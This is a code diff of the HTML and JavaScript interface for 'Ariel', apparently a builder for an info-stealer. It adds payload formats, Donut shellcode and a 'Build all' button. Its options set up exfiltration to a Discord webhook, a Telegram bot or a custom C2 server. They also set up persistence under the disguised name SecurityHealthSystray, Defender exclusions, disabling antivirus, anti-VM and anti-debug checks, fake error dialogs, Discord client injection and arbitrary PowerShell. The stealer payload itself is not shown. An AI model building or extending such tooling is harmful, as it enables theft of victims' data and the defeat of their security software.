@@ -2,162 +2,288 @@
 <html>
 <head>
 <meta charset="utf-8">
+<meta http-equiv="Content-Security-Policy" content="default-src 'self'; img-src 'self' data:; style-src 'self' 'unsafe-inline'; script-src 'self' 'unsafe-inline'">
 <title>Ariel Builder</title>
 <style>
-body { font: 13px "Segoe UI", sans-serif; margin: 16px; width: 360px; }
-label { display: block; margin-top: 8px; }
-input[type=text], input[type=password], textarea, select { width: 100%; box-sizing: border-box; }
-.row { margin-top: 12px; }
-.hidden { display: none; }
-.hint { margin-top: 4px; color: #666; font-size: 12px; }
-button { cursor: pointer; }
-#status { margin-top: 12px; min-height: 18px; color: #444; }
+:root { color-scheme: dark; }
+* { box-sizing: border-box; }
+body { font: 13px "Segoe UI", sans-serif; margin: 0; padding: 14px; width: 400px; background: #101010; color: #ddd; }
+header { display: flex; align-items: center; gap: 10px; margin-bottom: 4px; }
+header img { width: 30px; height: 30px; border-radius: 6px; }
+h1 { font-size: 15px; margin: 0; font-weight: 600; letter-spacing: .4px; }
+.sub { color: #6f6f6f; font-size: 11px; }
+details { border: 1px solid #262626; border-radius: 6px; margin-top: 8px; background: #171717; }
+details > summary { cursor: pointer; padding: 8px 10px; font-weight: 600; color: #bdbdbd; list-style: none; user-select: none; }
+details > summary::-webkit-details-marker { display: none; }
+details > summary::before { content: "+"; display: inline-block; width: 14px; color: #666; }
+details[open] > summary::before { content: "-"; }
+.body { padding: 0 10px 10px; }
+label { display: block; margin-top: 8px; color: #9a9a9a; }
+input[type=text], input[type=password], textarea, select { width: 100%; margin-top: 3px; padding: 5px 6px; background: #0c0c0c; color: #eee; border: 1px solid #2c2c2c; border-radius: 4px; font: inherit; }
+textarea { resize: vertical; }
+.check { display: flex; align-items: center; gap: 7px; margin-top: 9px; color: #cfcfcf; }
+.check input { margin: 0; }
+.row { display: flex; gap: 6px; margin-top: 12px; }
+.inline { display: flex; gap: 6px; }
+.inline input { flex: 1; }
+.inline button { flex: 0 0 auto; margin-top: 3px; padding: 6px 10px; }
+button { flex: 1; padding: 7px; background: #222; color: #ddd; border: 1px solid #333; border-radius: 4px; cursor: pointer; font: inherit; }
+button:hover { background: #2a2a2a; }
+button.primary { background: #3a6ea5; border-color: #3a6ea5; color: #fff; }
+button.primary:hover { background: #447bb5; }
+button:disabled { opacity: .45; cursor: default; }
+.hidden { display: none !important; }
+#log { margin: 10px 0 0; max-height: 132px; overflow: auto; white-space: pre-wrap; font: 11px Consolas, monospace; color: #8f8f8f; }
+#log:empty { display: none; }
 </style>
 </head>
 <body>
-<label>Built name<input type="text" id="name" value="ariel"></label>
-<label>Icon (.ico)<input type="text" id="icon" placeholder="optional"></label>
-<div class="row"><button type="button" id="pickIcon">Browse icon</button></div>
+<header>
+  <img src="icon.png" alt="">
+  <div>
+    <h1>Ariel</h1>
+    <div class="sub">payload builder</div>
+  </div>
+</header>
 
-<label><input type="checkbox" id="useDiscord" checked> Use Discord webhook</label>
-<div id="discordFields">
-  <label>Webhook<input type="text" id="webhook"></label>
-  <label>Embed thumbnail url<input type="text" id="thumbnailUrl" value="https://raw.githubusercontent.com/ihateapples/ariel-stealer/refs/heads/main/icon.png"></label>
-  <div class="hint">GitHub: ihateapples/ariel-stealer</div>
+<details open>
+<summary>Payload</summary>
+<div class="body">
+  <label>Name<input type="text" id="name" value="SecurityHealthSystray"></label>
+  <label>Icon</label>
+  <div class="inline">
+    <input type="text" id="icon" placeholder="optional .ico">
+    <button type="button" id="pickIcon">Browse</button>
+  </div>
+  <label>Format
+    <select id="format">
+      <option value="exe" selected>exe</option>
+      <option value="scr">scr</option>
+      <option value="dll">dll</option>
+      <option value="cpl">cpl</option>
+      <option value="ps1">ps1</option>
+      <option value="bat">bat</option>
+      <option value="cmd">cmd</option>
+      <option value="vbs">vbs</option>
+      <option value="js">js</option>
+      <option value="py">py</option>
+      <option value="jar">jar</option>
+      <option value="dat">dat</option>
+    </select>
+  </label>
+  <label id="donutRow" class="check"><input type="checkbox" id="donut"> Donut shellcode</label>
 </div>
-<label><input type="checkbox" id="useTelegram"> Use Telegram bot</label>
-<div id="telegramFields" class="hidden">
-  <label>Bot token<input type="password" id="token"></label>
-  <label>Chat id<input type="text" id="chat"></label>
-</div>
-<label><input type="checkbox" id="useC2"> Use custom C2</label>
-<div id="c2Fields" class="hidden">
-  <label>C2 url<input type="text" id="c2url"></label>
-  <label>C2 file field<input type="text" id="c2field" value="file"></label>
-  <label>C2 headers<textarea id="c2headers" rows="2"></textarea></label>
-  <label>C2 fields<textarea id="c2fields" rows="2" placeholder="key=value"></textarea></label>
-</div>
+</details>
 
-<label>Zip password<input type="password" id="password"></label>
-<label>CMake path (optional)<input type="text" id="cmake" placeholder="auto detect"></label>
+<details>
+<summary>Delivery</summary>
+<div class="body">
+  <label class="check"><input type="checkbox" id="startup"> Add to startup</label>
+  <div id="startupFields" class="hidden">
+    <label>Method
+      <select id="startupMethod">
+        <option value="user">HKCU Run + Startup</option>
+        <option value="task">Scheduled task (admin)</option>
+        <option value="hklm">HKLM Run (admin)</option>
+      </select>
+    </label>
+    <label>Process name<input type="text" id="startupName" value="SecurityHealthSystray.exe"></label>
+    <label>AppData folder<input type="text" id="appdataDir" value="SecurityHealthSystray"></label>
+  </div>
+  <label class="check"><input type="checkbox" id="requireAdmin"> Require admin</label>
+  <label class="check"><input type="checkbox" id="debug"> Debug console</label>
+</div>
+</details>
 
-<label><input type="checkbox" id="startup"> Add to startup</label>
-<label>Startup method
-  <select id="startupMethod">
-    <option value="user">HKCU Run + Startup folder</option>
-    <option value="task">Scheduled task, highest privileges</option>
-    <option value="hklm">HKLM Run, all users</option>
-  </select>
-</label>
-<label>Startup process name<input type="text" id="startupName" value="SecurityHealthSystray.exe"></label>
-<label>AppData folder<input type="text" id="appdataDir" value="SecurityHealthSystray"></label>
-<label><input type="checkbox" id="pingEveryone"> @everyone on Discord message</label>
-<label><input type="checkbox" id="defender"> Defender exclusions on target (needs admin there)</label>
-<label><input type="checkbox" id="screenshot"> Capture desktop screenshot</label>
-<label><input type="checkbox" id="debug"> Debug console</label>
-<label><input type="checkbox" id="requireAdmin"> Require admin on run</label>
-<label><input type="checkbox" id="fakeError"> Fake error message (non-blocking)</label>
-<label>Error title<input type="text" id="errorTitle" value="Error"></label>
-<label>Error message<input type="text" id="errorMessage" placeholder="message shown on run"></label>
-<label><input type="checkbox" id="antiVM"> Anti-VM</label>
-<label><input type="checkbox" id="antiDebug"> Anti-debug</label>
-<label><input type="checkbox" id="disableAV"> Disable Defender and block AV sites (needs admin on target)</label>
-<label>PowerShell command (runs once)<textarea id="psCommand" rows="4" placeholder="powershell commands"></textarea></label>
-<label><input type="checkbox" id="psEveryRun"> Run PowerShell command every startup run</label>
-<label><input type="checkbox" id="discordInjection"> Inject Discord desktop</label>
+<details open>
+<summary>Upload</summary>
+<div class="body">
+  <label class="check"><input type="checkbox" id="useDiscord" checked> Discord webhook</label>
+  <div id="discordFields">
+    <label>Webhook<input type="text" id="webhook"></label>
+    <label>Thumbnail URL<input type="text" id="thumbnailUrl" value="https://raw.githubusercontent.com/ihateapples/ariel-stealer/refs/heads/main/icon.png"></label>
+    <label class="check"><input type="checkbox" id="pingEveryone"> @everyone</label>
+  </div>
+  <label class="check"><input type="checkbox" id="useTelegram"> Telegram bot</label>
+  <div id="telegramFields" class="hidden">
+    <label>Bot token<input type="password" id="token"></label>
+    <label>Chat ID<input type="text" id="chat"></label>
+  </div>
+  <label class="check"><input type="checkbox" id="useC2"> Custom C2</label>
+  <div id="c2Fields" class="hidden">
+    <label>URL<input type="text" id="c2url"></label>
+    <label>File field<input type="text" id="c2field" value="file"></label>
+    <label>Headers<textarea id="c2headers" rows="2"></textarea></label>
+    <label>Fields<textarea id="c2fields" rows="2" placeholder="key=value"></textarea></label>
+  </div>
+  <label>ZIP password<input type="password" id="password"></label>
+</div>
+</details>
+
+<details>
+<summary>Evasion</summary>
+<div class="body">
+  <label class="check"><input type="checkbox" id="defender"> Defender exclusions</label>
+  <label class="check"><input type="checkbox" id="antiVM"> Anti-VM</label>
+  <label class="check"><input type="checkbox" id="antiDebug"> Anti-debug</label>
+  <label class="check"><input type="checkbox" id="disableAV"> Disable Defender and block AV sites</label>
+</div>
+</details>
+
+<details>
+<summary>Extras</summary>
+<div class="body">
+  <label class="check"><input type="checkbox" id="screenshot"> Screenshot</label>
+  <label class="check"><input type="checkbox" id="fakeError"> Fake error</label>
+  <div id="errorFields" class="hidden">
+    <label>Title<input type="text" id="errorTitle" value="Error"></label>
+    <label>Message<input type="text" id="errorMessage"></label>
+  </div>
+  <label class="check"><input type="checkbox" id="discordInjection"> Discord injection</label>
+  <label>PowerShell command<textarea id="psCommand" rows="3"></textarea></label>
+  <label class="check"><input type="checkbox" id="psEveryRun"> Run every startup</label>
+  <label>CMake path<input type="text" id="cmake" placeholder="auto"></label>
+</div>
+</details>
 
 <div class="row">
-  <button type="button" id="saveConfig">Save config</button>
-  <button id="build">Build</button>
+  <button type="button" id="saveConfig">Save</button>
+  <button type="button" id="reveal" disabled>Show file</button>
 </div>
-<div id="status"></div>
+<div class="row">
+  <button type="button" id="build">Build</button>
+  <button type="button" id="buildAll" class="primary">Build all</button>
+</div>
+<pre id="log"></pre>
+
 <script>
+const byId = (id) => document.getElementById(id);
+
 function collectValues() {
-  const useDiscord = document.getElementById('useDiscord').checked;
-  const useTelegram = document.getElementById('useTelegram').checked;
-  const useC2 = document.getElementById('useC2').checked;
+  const useDiscord = byId('useDiscord').checked;
+  const useTelegram = byId('useTelegram').checked;
+  const useC2 = byId('useC2').checked;
   return {
-    name: document.getElementById('name').value,
-    icon: document.getElementById('icon').value,
-    cmake: document.getElementById('cmake').value,
+    name: byId('name').value,
+    icon: byId('icon').value,
+    cmake: byId('cmake').value,
+    format: byId('format').value,
+    donut: byId('donut').checked,
     useDiscord,
     useTelegram,
     useC2,
-    webhook: useDiscord ? document.getElementById('webhook').value : '',
-    thumbnailUrl: useDiscord ? document.getElementById('thumbnailUrl').value : '',
-    token: useTelegram ? document.getElementById('token').value : '',
-    chat: useTelegram ? document.getElementById('chat').value : '',
-    c2url: useC2 ? document.getElementById('c2url').value : '',
-    c2field: useC2 ? document.getElementById('c2field').value : '',
-    c2headers: useC2 ? document.getElementById('c2headers').value : '',
-    c2fields: useC2 ? document.getElementById('c2fields').value : '',
-    password: document.getElementById('password').value,
-    install: document.getElementById('startup').checked,
-    startupMethod: document.getElementById('startupMethod').value,
-    startupName: document.getElementById('startupName').value,
-    appdataDir: document.getElementById('appdataDir').value,
-    pingEveryone: document.getElementById('pingEveryone').checked,
-    defender: document.getElementById('defender').checked,
-    screenshot: document.getElementById('screenshot').checked,
-    debug: document.getElementById('debug').checked,
-    requireAdmin: document.getElementById('requireAdmin').checked,
-    fakeError: document.getElementById('fakeError').checked,
-    errorTitle: document.getElementById('errorTitle').value,
-    errorMessage: document.getElementById('errorMessage').value,
-    antiVM: document.getElementById('antiVM').checked,
-    antiDebug: document.getElementById('antiDebug').checked,
-    disableAV: document.getElementById('disableAV').checked,
-    psCommand: document.getElementById('psCommand').value,
-    psEveryRun: document.getElementById('psEveryRun').checked,
-    discordInjection: document.getElementById('discordInjection').checked,
+    webhook: useDiscord ? byId('webhook').value : '',
+    thumbnailUrl: useDiscord ? byId('thumbnailUrl').value : '',
+    token: useTelegram ? byId('token').value : '',
+    chat: useTelegram ? byId('chat').value : '',
+    c2url: useC2 ? byId('c2url').value : '',
+    c2field: useC2 ? byId('c2field').value : '',
+    c2headers: useC2 ? byId('c2headers').value : '',
+    c2fields: useC2 ? byId('c2fields').value : '',
+    password: byId('password').value,
+    install: byId('startup').checked,
+    startupMethod: byId('startupMethod').value,
+    startupName: byId('startupName').value,
+    appdataDir: byId('appdataDir').value,
+    pingEveryone: byId('pingEveryone').checked,
+    defender: byId('defender').checked,
+    screenshot: byId('screenshot').checked,
+    debug: byId('debug').checked,
+    requireAdmin: byId('requireAdmin').checked,
+    fakeError: byId('fakeError').checked,
+    errorTitle: byId('errorTitle').value,
+    errorMessage: byId('errorMessage').value,
+    antiVM: byId('antiVM').checked,
+    antiDebug: byId('antiDebug').checked,
+    disableAV: byId('disableAV').checked,
+    psCommand: byId('psCommand').value,
+    psEveryRun: byId('psEveryRun').checked,
+    discordInjection: byId('discordInjection').checked,
   };
 }
 
 function updateVisibility() {
-  const discord = document.getElementById('useDiscord').checked;
-  const telegram = document.getElementById('useTelegram').checked;
-  const c2 = document.getElementById('useC2').checked;
-  document.getElementById('discordFields').classList.toggle('hidden', !discord);
-  document.getElementById('telegramFields').classList.toggle('hidden', !telegram);
-  document.getElementById('c2Fields').classList.toggle('hidden', !c2);
+  const discord = byId('useDiscord').checked;
+  const telegram = byId('useTelegram').checked;
+  const c2 = byId('useC2').checked;
+  const startup = byId('startup').checked;
+  const fakeError = byId('fakeError').checked;
+  byId('discordFields').classList.toggle('hidden', !discord);
+  byId('telegramFields').classList.toggle('hidden', !telegram);
+  byId('c2Fields').classList.toggle('hidden', !c2);
+  byId('startupFields').classList.toggle('hidden', !startup);
+  byId('errorFields').classList.toggle('hidden', !fakeError);
 }
 
-document.getElementById('useDiscord').addEventListener('change', (event) => {
-  if (event.target.checked) document.getElementById('useTelegram').checked = false;
-  updateVisibility();
-});
-document.getElementById('useTelegram').addEventListener('change', (event) => {
-  if (event.target.checked) document.getElementById('useDiscord').checked = false;
-  updateVisibility();
-});
-document.getElementById('useC2').addEventListener('change', updateVisibility);
+const logEl = byId('log');
+function pushLog(text) {
+  logEl.textContent += String(text) + '\n';
+  logEl.scrollTop = logEl.scrollHeight;
+}
 
-document.getElementById('pickIcon').addEventListener('click', async () => {
+byId('useDiscord').addEventListener('change', (event) => {
+  if (event.target.checked) byId('useTelegram').checked = false;
+  updateVisibility();
+});
+byId('useTelegram').addEventListener('change', (event) => {
+  if (event.target.checked) byId('useDiscord').checked = false;
+  updateVisibility();
+});
+byId('useC2').addEventListener('change', updateVisibility);
+byId('startup').addEventListener('change', updateVisibility);
+byId('fakeError').addEventListener('change', updateVisibility);
+byId('format').addEventListener('change', updateVisibility);
+
+byId('pickIcon').addEventListener('click', async () => {
   const chosen = await window.ariel.pickIcon();
-  if (chosen) document.getElementById('icon').value = chosen;
+  if (chosen) byId('icon').value = chosen;
 });
 
-window.ariel.onBuildStatus((text) => {
-  document.getElementById('status').textContent = text;
-});
+window.ariel.onBuildStatus(pushLog);
 
-document.getElementById('saveConfig').addEventListener('click', async () => {
-  const status = document.getElementById('status');
+byId('saveConfig').addEventListener('click', async () => {
   try {
     await window.ariel.saveConfig(collectValues());
-    status.textContent = 'config saved';
+    pushLog('config saved');
   } catch (error) {
-    status.textContent = String(error.message || error);
+    pushLog(String(error.message || error));
   }
 });
 
-document.getElementById('build').addEventListener('click', async () => {
-  const status = document.getElementById('status');
-  status.textContent = 'working...';
+byId('reveal').addEventListener('click', async () => {
+  const shown = await window.ariel.revealOutput();
+  if (!shown) pushLog('no build to show');
+});
+
+async function runBuild(action) {
+  const build = byId('build');
+  const buildAll = byId('buildAll');
+  const reveal = byId('reveal');
+  logEl.textContent = '';
+  build.disabled = true;
+  buildAll.disabled = true;
+  reveal.disabled = true;
+  pushLog('building...');
   try {
-    status.textContent = await window.ariel.build(collectValues());
+    const result = await action(collectValues());
+    pushLog(result);
+    reveal.disabled = false;
   } catch (error) {
-    status.textContent = String(error.message || error);
+    pushLog(String(error.message || error));
+  } finally {
+    build.disabled = false;
+    buildAll.disabled = false;
+  }
+}
+
+byId('build').addEventListener('click', () => runBuild(window.ariel.build));
+byId('buildAll').addEventListener('click', () => runBuild(window.ariel.buildAll));
+
+document.addEventListener('keydown', (event) => {
+  if ((event.ctrlKey || event.metaKey) && event.key === 'Enter') {
+    event.preventDefault();
+    if (event.shiftKey) byId('buildAll').click();
+    else byId('build').click();
   }
 });
 
@@ -181,21 +307,21 @@ document.getElementById('build').addEventListener('click', async () => {
     thumbnailUrl: 'thumbnailUrl', c2url: 'c2url', c2field: 'c2field', c2headers: 'c2headers',
     c2fields: 'c2fields', errorTitle: 'errorTitle', errorMessage: 'errorMessage',
     startupName: 'startupName', appdataDir: 'appdataDir', startupMethod: 'startupMethod',
-    psCommand: 'psCommand',
+    psCommand: 'psCommand', format: 'format',
   };
   const checks = {
     startup: 'startup', pingEveryone: 'pingEveryone', defender: 'defender',
     screenshot: 'screenshot', debug: 'debug',
     requireAdmin: 'requireAdmin', fakeError: 'fakeError', discordInjection: 'discordInjection',
     antiVM: 'antiVM', antiDebug: 'antiDebug', disableAV: 'disableAV',
-    psEveryRun: 'psEveryRun',
+    psEveryRun: 'psEveryRun', donut: 'donut',
     useDiscord: 'useDiscord', useTelegram: 'useTelegram', useC2: 'useC2',
   };
   for (const [id, key] of Object.entries(texts)) {
-    if (saved[key] !== undefined) document.getElementById(id).value = saved[key];
+    if (saved[key] !== undefined) byId(id).value = saved[key];
   }
   for (const [id, key] of Object.entries(checks)) {
-    document.getElementById(id).checked = Boolean(saved[key]);
+    byId(id).checked = Boolean(saved[key]);
   }
   updateVisibility();
 })();
